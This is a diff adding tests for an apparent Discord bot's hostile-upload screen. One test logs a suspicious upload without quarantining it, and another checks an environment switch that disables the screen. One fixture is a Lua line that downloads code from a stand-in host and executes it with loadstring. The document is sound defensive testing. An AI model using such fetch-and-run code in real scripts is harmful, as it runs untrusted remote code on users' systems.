@@ -184,3 +184,38 @@ test('formatEvent is one bounded line', () => {
   const line = formatEvent({ at: '2026-01-02T03:04:05.678Z', type: 'command', userId: '1' });
   assert.equal(line, '2026-01-02 03:04:05Z command userId=1');
 });
+
+test('a reportable upload is logged and still analysed', async () => {
+  const dir = tmpdir();
+  const audit = createAuditLog({ filePath: path.join(dir, 'audit.jsonl') });
+  const quarantined = [];
+  const screen = createHostileScreen({
+    config: { ownerId: 'owner-id' },
+    audit,
+    quarantiner: (...args) => { quarantined.push(args); return { stored: true, sha256: 'b'.repeat(64) }; },
+    channelResolver: async () => null,
+  });
+  const message = { author: { id: 'member-id', username: 'member' }, guildId: 'g', channelId: 'c', id: 'm1', client: {} };
+  const input = { name: 'loader.lua', buffer: Buffer.from('local b = HttpGet("https://x.test/a.lua")\nloadstring(b)()\n', 'utf8') };
+  const result = await screen(message, input, { reply: async () => {} });
+  assert.equal(result, null, 'the job continues');
+  assert.equal(quarantined.length, 0, 'nothing is quarantined for a report-only finding');
+  const event = audit.tail(5).find(entry => entry.type === 'upload_reported');
+  assert.ok(event);
+  assert.equal(event.userId, 'member-id');
+  assert.deepEqual(event.findings.map(finding => finding.id), ['exfiltration']);
+  fs.rmSync(dir, { recursive: true, force: true });
+});
+
+test('HOSTILE_SCREEN=off turns the pre-filter off entirely', async () => {
+  const screen = createHostileScreen({ config: {}, channelResolver: async () => null });
+  const saved = process.env.HOSTILE_SCREEN;
+  process.env.HOSTILE_SCREEN = 'off';
+  try {
+    const input = { name: 'loot.lua', buffer: Buffer.from(LOOT, 'utf8') };
+    const message = { author: { id: 'u', username: 'u' }, guildId: 'g', channelId: 'c', id: 'm', client: {} };
+    assert.equal(await screen(message, input, { reply: async () => {} }), null);
+  } finally {
+    if (saved === undefined) delete process.env.HOSTILE_SCREEN; else process.env.HOSTILE_SCREEN = saved;
+  }
+});
